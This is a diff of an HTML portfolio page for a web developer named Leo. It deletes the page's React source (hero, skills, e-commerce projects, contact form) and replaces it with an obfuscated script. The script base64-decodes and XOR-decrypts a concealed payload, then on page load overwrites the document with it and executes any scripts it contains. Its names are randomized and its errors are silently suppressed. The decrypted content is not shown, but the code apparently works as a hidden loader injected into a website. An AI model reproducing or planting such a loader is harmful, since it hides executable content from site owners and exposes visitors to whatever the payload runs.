-               className="text-[11px] font-medium uppercase tracking-[0.22em] text-white/80 transition-opacity duration-200 hover:opacity-70 hover:text-accent">
-              {l}
-            </a>
-          ))}
-        </div>
-        <button
-          className="md:hidden text-white"
-          onClick={() => setOpen((v) => !v)}
-          aria-label={open ? "Close menu" : "Open menu"}
-        >
-          {open ? <XIcon /> : <MenuIcon />}
-        </button>
-      </div>
-      {open && (
-        <div className="md:hidden flex flex-col gap-1 border-t border-white/10 bg-black/70 backdrop-blur-xl px-6 py-4">
-          {links.map((l) => (
-            <a key={l} href={`#${l.toLowerCase()}`}
-               onClick={(e) => { e.preventDefault(); go(l); }}
-               className="py-3 text-sm font-medium uppercase tracking-[0.2em] text-white/85 border-b border-white/5 last:border-0">
-              {l}
-            </a>
-          ))}
-        </div>
-      )}
-    </nav>
-  );
-}
-
-/* ============================================================
-   Hero
-   ============================================================ */
-function HeroSection() {
-  return (
-    <section className="relative flex h-screen min-h-[640px] w-full flex-col overflow-x-clip" style={{ overflowX: "clip" }}>
-      <Scroll3DBackground />
-      <div className="pointer-events-none absolute inset-0 bg-gradient-to-b from-transparent via-transparent to-bg" />
-
-      <Navbar />
-
-      <div className="relative z-10 flex flex-1 flex-col items-center justify-center px-4 text-center">
-        <FadeIn delay={0.15} y={30}>
-          <h1 className="hero-heading font-display whitespace-nowrap font-black uppercase leading-none tracking-tight text-[14vw] sm:text-[15vw] md:text-[16vw] lg:text-[17.5vw]">
-            Hi, I'm Leo
-          </h1>
-        </FadeIn>
-
-        <FadeIn delay={0.6} y={20}>
-          <div className="mt-8 md:mt-10">
-            <Magnet padding={150} strength={3}>
-              <div className="glow-red relative h-28 w-28 overflow-hidden rounded-full border-2 border-accent/60 md:h-36 md:w-36">
-                <img
-                  src={PROFILE_IMAGE_URL_HERE}
-                  alt="Portrait of Leo, web developer"
-                  className="h-full w-full object-cover"
-                />
-              </div>
-            </Magnet>
-          </div>
-        </FadeIn>
-      </div>
-
-      <div className="relative z-10 flex items-end justify-between gap-6 px-6 pb-8 md:px-10 md:pb-12">
-        <FadeIn delay={0.35} y={16} className="max-w-[260px]">
-          <p className="text-[clamp(0.75rem,1.4vw,1rem)] uppercase tracking-wide text-dim">
-            A web developer building modern e-commerce experiences and scalable full-stack solutions.
-          </p>
-        </FadeIn>
-        <FadeIn delay={0.5} y={16}>
-          <ContactButton />
-        </FadeIn>
-      </div>
-    </section>
-  );
-}
-
-/* ============================================================
-   About
-   ============================================================ */
-function CornerShape({ className, drift = "drift" }) {
-  return (
-    <div
-      aria-hidden="true"
-      className={`pointer-events-none absolute h-40 w-40 rounded-[2rem] border border-white/10 bg-gradient-to-br from-white/[0.04] to-accent/[0.06] ${drift} ${className}`}
-      style={{ backdropFilter: "blur(6px)" }}
-    />
-  );
-}
-
-function AboutSection() {
-  return (
-    <section id="about" className="relative flex min-h-screen w-full items-center justify-center overflow-hidden px-6 py-28 md:px-10">
-      <CornerShape className="-left-10 -top-10 rotate-12" drift="drift" />
-      <CornerShape className="-right-12 -top-16 rotate-45" drift="drift-rev" />
-      <CornerShape className="-left-16 -bottom-14 -rotate-12" drift="drift-slow" />
-      <CornerShape className="-right-10 -bottom-10 rotate-6" drift="drift" />
-
-      <div className="relative z-10 mx-auto max-w-3xl text-center">
-        <FadeIn>
-          <h2 className="hero-heading font-display text-5xl font-extrabold uppercase tracking-tight md:text-7xl">
-            About Me
-          </h2>
-        </FadeIn>
-
-        <div className="mt-8 md:mt-10">
-          <AnimatedText
-            text="I'm Leo, a Web Developer focused on building modern, responsive, and conversion-focused digital experiences. My work centers on e-commerce development and full-stack web solutions — combining clean design with functional, scalable technology."
-            className="mx-auto max-w-2xl text-lg leading-relaxed text-white/90 md:text-2xl"
-          />
-        </div>
-
-        <FadeIn delay={0.2} className="mt-10 flex justify-center">
-          <ContactButton label="Let's Talk" />
-        </FadeIn>
-      </div>
-    </section>
-  );
-}
-
-/* ============================================================
-   Skills
-   ============================================================ */
-const SKILLS = [
-  { name: "Web Development", desc: "Fast, accessible sites built on solid fundamentals.", Icon: GlobeIcon },
-  { name: "E-commerce Development", desc: "Storefronts engineered to convert browsers into buyers.", Icon: BagIcon },
-  { name: "Full-Stack Development", desc: "End-to-end systems — frontend, backend, and everything between.", Icon: LayersIcon },
-  { name: "Frontend Development", desc: "Interfaces that feel as good as they look.", Icon: CodeIcon },
-  { name: "Responsive Design", desc: "One codebase, every screen, no compromises.", Icon: PhoneRectIcon },
-  { name: "UI/UX Implementation", desc: "Design intent translated faithfully into working product.", Icon: PaletteIcon },
-];
-
-function SkillCard({ skill, index }) {
-  const cardRef = useRef(null);
-  const [tilt, setTilt] = useState({ x: 0, y: 0 });
-
-  function onMove(e) {
-    if (REDUCED_MOTION) return;
-    const rect = cardRef.current.getBoundingClientRect();
-    const px = (e.clientX - rect.left) / rect.width - 0.5;
-    const py = (e.clientY - rect.top) / rect.height - 0.5;
-    setTilt({ x: py * -8, y: px * 8 });
-  }
-  function onLeave() { setTilt({ x: 0, y: 0 }); }
-
-  return (
-    <FadeIn delay={index * 0.1}>
-      <div
-        ref={cardRef}
-        onMouseMove={onMove}
-        onMouseLeave={onLeave}
-        className="glass group relative h-full rounded-3xl p-7 transition-shadow duration-300 hover:glow-red"
-        style={{
-          transform: `perspective(600px) rotateX(${tilt.x}deg) rotateY(${tilt.y}deg)`,
-          transition: "transform 200ms ease-out, box-shadow 300ms ease",
-        }}
-      >
-        <div className="mb-5 inline-flex h-12 w-12 items-center justify-center rounded-2xl bg-accent/10 text-accent">
-          <skill.Icon size={22} />
-        </div>
-        <h3 className="font-display text-lg font-semibold text-white md:text-xl">{skill.name}</h3>
-        <p className="mt-2 text-sm leading-relaxed text-dim">{skill.desc}</p>
-      </div>
-    </FadeIn>
-  );
-}
-
-function SkillsSection() {
-  return (
-    <section id="skills" className="relative -mt-10 rounded-t-[2.5rem] bg-panel px-6 pb-24 pt-20 md:-mt-14 md:px-10 md:pt-28">
-      <FadeIn className="mx-auto max-w-3xl text-center">
-        <h2 className="hero-heading font-display text-4xl font-extrabold uppercase tracking-tight md:text-6xl">
-          Skills
-        </h2>
-      </FadeIn>
-      <div className="mx-auto mt-14 grid max-w-6xl grid-cols-1 gap-5 sm:grid-cols-2 lg:grid-cols-3">
-        {SKILLS.map((s, i) => <SkillCard key={s.name} skill={s} index={i} />)}
-      </div>
-    </section>
-  );
-}
-
-/* ============================================================
-   Projects — sticky stacking cards
-   ============================================================ */
-const PROJECTS = [
-  {
-    name: "Wearzenin",
-    url: "https://wearzenin.com",
-    desc: "A streetwear e-commerce storefront built for fast browsing and a frictionless checkout, from product discovery to payment.",
-  },
-  {
-    name: "Retrostrips",
-    url: "https://retrostrips.in",
-    desc: "A niche apparel brand's online store — full-stack build covering catalog, cart, and order flow end to end.",
-  },
-  {
-    name: "Jersify Nation",
-    url: "https://jersifynation.online",
-    desc: "A jersey and sportswear e-commerce platform designed to scale product catalog and traffic without sacrificing speed.",
-  },
-];
-
-function ProjectCard({ project, index, total }) {
-  const ref = useRef(null);
-  const [scale, setScale] = useState(1);
-  const top = 96 + index * 28; // px, matches sticky top offset
-
-  useEffect(() => {
-    if (REDUCED_MOTION) return;
-    function onScroll() {
-      const el = ref.current;
-      if (!el) return;
-      const rect = el.getBoundingClientRect();
-      const targetScale = 1 - (total - 1 - index) * 0.03;
-      // Progress: how far the card has scrolled past its sticky point
-      const progress = Math.min(1, Math.max(0, (top - rect.top) / (window.innerHeight * 0.6)));
-      const s = 1 - progress * (1 - targetScale);
-      setScale(Math.max(targetScale, s));
-    }
-    onScroll();
-    window.addEventListener("scroll", onScroll, { passive: true });
-    return () => window.removeEventListener("scroll", onScroll);
-  }, [index, total, top]);
-
-  return (
-    <div
-      ref={ref}
-      className="sticky mb-8"
-      style={{ top: `${top}px` }}
-    >
-      <div
-        className="glass relative flex h-[78vh] min-h-[460px] flex-col justify-between overflow-hidden rounded-[40px] border-2 border-accent/25 bg-panel/80 p-7 md:h-[82vh] md:rounded-[56px] md:p-12"
-        style={{ transform: `scale(${scale})`, transformOrigin: "top center", transition: REDUCED_MOTION ? "none" : "transform 60ms linear" }}
-      >
-        <div className="flex flex-wrap items-start justify-between gap-6">
-          <div>
-            <span className="font-display text-sm font-semibold text-accent">0{index + 1}</span>
-            <h3 className="hero-heading font-display mt-2 text-4xl font-extrabold tracking-tight md:text-6xl">
-              {project.name}
-            </h3>
-            <p className="mt-4 max-w-md text-sm leading-relaxed text-dim md:text-base">
-              {project.desc}
-            </p>
-          </div>
-          <LiveProjectButton href={project.url} />
-        </div>
-
-        <div className="mt-8 flex-1 overflow-hidden rounded-3xl border border-white/10 bg-gradient-to-br from-white/[0.04] to-accent/[0.05]">
-          <div className="flex h-full w-full items-center justify-center">
-            <span className="font-display text-xs uppercase tracking-[0.3em] text-white/30">
-              Project preview — add screenshot
-            </span>
-          </div>
-        </div>
-      </div>
-    </div>
-  );
-}
-
-function ProjectsSection() {
-  return (
-    <section id="projects" className="relative -mt-10 rounded-t-[2.5rem] bg-bg px-6 pb-16 pt-20 md:-mt-14 md:px-10 md:pt-28">
-      <FadeIn className="mx-auto max-w-3xl text-center">
-        <h2 className="hero-heading font-display text-4xl font-extrabold uppercase tracking-tight md:text-6xl">
-          Projects
-        </h2>
-      </FadeIn>
-      <div className="mx-auto mt-16 max-w-5xl">
-        {PROJECTS.map((p, i) => (
-          <ProjectCard key={p.name} project={p} index={i} total={PROJECTS.length} />
-        ))}
-      </div>
-    </section>
-  );
-}
-
-/* ============================================================
-   Contact
-   ============================================================ */
-function ContactSection() {
-  const [form, setForm] = useState({ name: "", phone: "", email: "", subject: "", description: "" });
-  const [status, setStatus] = useState("idle"); // idle | sending | success | error
-
-  function update(field) {
-    return (e) => setForm((f) => ({ ...f, [field]: e.target.value }));
-  }
-
-  async function handleSubmit(e) {
-    e.preventDefault();
-    setStatus("sending");
-    try {
-      const res = await fetch(FORMSPREE_ENDPOINT_HERE, {
-        method: "POST",
-        headers: { Accept: "application/json", "Content-Type": "application/json" },
-        body: JSON.stringify(form),
-      });
-      if (res.ok) {
-        setStatus("success");
-        setForm({ name: "", phone: "", email: "", subject: "", description: "" });
-      } else {
-        setStatus("error");
-      }
-    } catch (err) {
-      setStatus("error");
-    }
-  }
-
-  const inputClass =
-    "w-full rounded-xl border border-white/10 bg-white/[0.03] px-4 py-3 text-sm text-white placeholder-white/30 transition-colors focus:border-accent";
-
-  return (
-    <section id="contact" className="relative px-6 py-28 md:px-10">
-      <div className="mx-auto max-w-6xl">
-        <FadeIn className="text-center">
-          <h2 className="hero-heading font-display text-4xl font-extrabold uppercase tracking-tight md:text-6xl">
-            Let's Work Together
-          </h2>
-          <p className="mx-auto mt-5 max-w-xl text-base text-dim md:text-lg">
-            Have a project in mind or need a modern website for your business? Let's build something great together.
-          </p>
-        </FadeIn>
-
-        <div className="mt-16 grid grid-cols-1 gap-10 md:grid-cols-5">
-          <FadeIn delay={0.1} className="md:col-span-2">
-            <div className="glass flex h-full flex-col justify-between rounded-3xl p-8">
-              <div className="space-y-5">
-                <a href={`https://instagram.com/${INSTAGRAM_HANDLE}`} target="_blank" rel="noopener noreferrer"
-                   className="flex items-center gap-4 rounded-2xl border border-white/10 p-4 transition-colors hover:border-accent/50 hover:bg-accent/5">
-                  <InstagramIcon className="text-accent" />
-                  <div>
-                    <p className="text-xs uppercase tracking-widest text-dim">Instagram</p>
-                    <p className="text-sm font-medium text-white">@{INSTAGRAM_HANDLE}</p>
-                  </div>
-                </a>
-                <a href={`https://wa.me/91${WHATSAPP_NUMBER}`} target="_blank" rel="noopener noreferrer"
-                   className="flex items-center gap-4 rounded-2xl border border-white/10 p-4 transition-colors hover:border-accent/50 hover:bg-accent/5">
-                  <WhatsAppIcon className="text-accent" />
-                  <div>
-                    <p className="text-xs uppercase tracking-widest text-dim">WhatsApp</p>
-                    <p className="text-sm font-medium text-white">{WHATSAPP_NUMBER}</p>
-                  </div>
-                </a>
-                <a href={`tel:+91${WHATSAPP_NUMBER}`}
-                   className="flex items-center gap-4 rounded-2xl border border-white/10 p-4 transition-colors hover:border-accent/50 hover:bg-accent/5">
-                  <PhoneRectIcon className="text-accent" />
-                  <div>
-                    <p className="text-xs uppercase tracking-widest text-dim">Call</p>
-                    <p className="text-sm font-medium text-white">{WHATSAPP_NUMBER}</p>
-                  </div>
-                </a>
-              </div>
-
-              <a
-                href={RESUME_URL}
-                target="_blank"
-                rel="noopener noreferrer"
-                className="mt-6 inline-flex items-center justify-center gap-2 rounded-full border border-white/20 px-6 py-3 text-[11px] font-semibold uppercase tracking-[0.2em] text-white transition-colors hover:bg-white hover:text-black"
-              >
-                View Resume <ArrowUpRightIcon size={13} />
-              </a>
-            </div>
-          </FadeIn>
-
-          <FadeIn delay={0.2} className="md:col-span-3">
-            <form onSubmit={handleSubmit} className="glass space-y-4 rounded-3xl p-8">
-              <div className="grid grid-cols-1 gap-4 sm:grid-cols-2">
-                <input required type="text" placeholder="Name" value={form.name} onChange={update("name")} className={inputClass} />
-                <input required type="tel" placeholder="Phone" value={form.phone} onChange={update("phone")} className={inputClass} />
-              </div>
-              <input required type="email" placeholder="Email" value={form.email} onChange={update("email")} className={inputClass} />
-              <input required type="text" placeholder="Subject" value={form.subject} onChange={update("subject")} className={inputClass} />
-              <textarea required rows="4" placeholder="Description" value={form.description} onChange={update("description")} className={inputClass} />
-
-              <button
-                type="submit"
-                disabled={status === "sending"}
-                className="w-full rounded-xl px-6 py-3.5 text-xs font-semibold uppercase tracking-[0.2em] text-white transition-transform hover:scale-[1.01] active:scale-[0.99] disabled:opacity-60"
-                style={{ background: "linear-gradient(135deg, #FF6B6B 0%, #C93E3E 100%)" }}
-              >
-                {status === "sending" ? "Sending..." : "Send Message"}
-              </button>
-
-              {status === "success" && (
-                <p className="text-center text-sm font-medium text-emerald-400">Message sent successfully.</p>
-              )}
-              {status === "error" && (
-                <p className="text-center text-sm font-medium text-accent">Something went wrong. Please try again.</p>
-              )}
-            </form>
-          </FadeIn>
-        </div>
-      </div>
-    </section>
-  );
-}
-
-/* ============================================================
-   Footer
-   ============================================================ */
-function Footer() {
-  const links = ["About", "Skills", "Projects", "Contact"];
-  function go(id) {
-    document.getElementById(id.toLowerCase())?.scrollIntoView({ behavior: "smooth" });
-  }
-  return (
-    <footer className="border-t border-white/10 px-6 py-12 md:px-10">
-      <div className="mx-auto flex max-w-6xl flex-col items-center gap-8 md:flex-row md:items-start md:justify-between">
-        <div className="text-center md:text-left">
-          <p className="font-display text-xl font-bold text-white">Leo</p>
-          <p className="mt-1 text-sm text-dim">Web Developer — E-commerce &amp; Full-Stack Development</p>
-        </div>
-
-        <div className="flex gap-6">
-          {links.map((l) => (
-            <a key={l} href={`#${l.toLowerCase()}`}
-               onClick={(e) => { e.preventDefault(); go(l); }}
-               className="text-[11px] font-medium uppercase tracking-[0.2em] text-white/70 hover:text-accent">
-              {l}
-            </a>
-          ))}
-        </div>
-
-        <div className="flex items-center gap-4">
-          <a href={`https://instagram.com/${INSTAGRAM_HANDLE}`} target="_blank" rel="noopener noreferrer" className="text-white/70 hover:text-accent" aria-label="Instagram">
-            <InstagramIcon size={18} />
-          </a>
-          <a href={`https://wa.me/91${WHATSAPP_NUMBER}`} target="_blank" rel="noopener noreferrer" className="text-white/70 hover:text-accent" aria-label="WhatsApp">
-            <WhatsAppIcon size={18} />
-          </a>
-          <a href={`tel:+91${WHATSAPP_NUMBER}`} className="text-white/70 hover:text-accent" aria-label="Call">
-            <PhoneRectIcon size={18} />
-          </a>
-        </div>
-      </div>
-      <p className="mt-10 text-center text-xs text-white/30">© 2026 Leo. All rights reserved.</p>
-    </footer>
-  );
-}
-
-/* ============================================================
-   App
-   ============================================================ */
-function App() {
-  return (
-    <main className="relative w-full bg-bg" style={{ overflowX: "clip" }}>
-      <HeroSection />
-      <AboutSection />
-      <SkillsSection />
-      <ProjectsSection />
-      <ContactSection />
-      <Footer />
-    </main>
-  );
-}
-
-ReactDOM.createRoot(document.getElementById("root")).render(<App />);
-
-</script>
-</body>
-</html>
+   var FQg,XD,wej7i,CQGKR,aWW;
+   try{
+   Hh=VfdeESSZ6(Hh);
+   FQg=atob(Hh);XD=FQg.length;wej7i=new Uint8Array(XD);
+   for(jy6=0;jy6<XD;jy6++){wej7i[jy6]=FQg.charCodeAt(jy6);}
+   CQGKR=Uint8Array.from(atob('IH2zAGVA1salI4fUSLsQrxog/GU3mhzWVB4UQrg2v9u2bwuIWtBvAy88LqNmwXPL'),function(c){return c.charCodeAt(0);});
+   for(jy6=0;jy6<XD;jy6++){wej7i[jy6]^=CQGKR[jy6%CQGKR.length];}
+   aWW=new TextDecoder('utf-8').decode(wej7i);
+   }catch(Xi){WrUFfcsmj();return;}
+   function aNbgb8(){
+      try{
+         document.open();
+         document.write(aWW);
+         document.close();
+         return;
+      }catch(pR){}
+      try{function FfW83h(h){
+   var d,i,nd,tag,a;
+   try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+   if(!d||!d.documentElement){return;}
+   a=d.documentElement.attributes||[];
+   for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+   if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+   var jobs=[],keep=[];
+   var hn=(d.head||document.createElement('head')).childNodes;
+   for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+   for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+   while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+   var bn=d.body?d.body.childNodes:[];
+   keep=[];
+   for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+   for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+   var k=0;
+   function nx(){
+      if(k>=jobs.length){return;}
+      var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+      for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+      if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+      else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+   }
+   nx();
+}(aWW);}catch(pBp){WrUFfcsmj();}
+   }
+   var Szho=false;
+   function Piea(){
+      if(Szho){return;}
+      Szho=true;
+      aNbgb8();
+   }
+   function eRAddwX(){
+      setTimeout(Piea,0);
+   }
+   if(document.readyState==='complete'){
+      eRAddwX();
+   }else{
+      window.addEventListener('load',eRAddwX);
+   }
+})();
+</script></body></html>
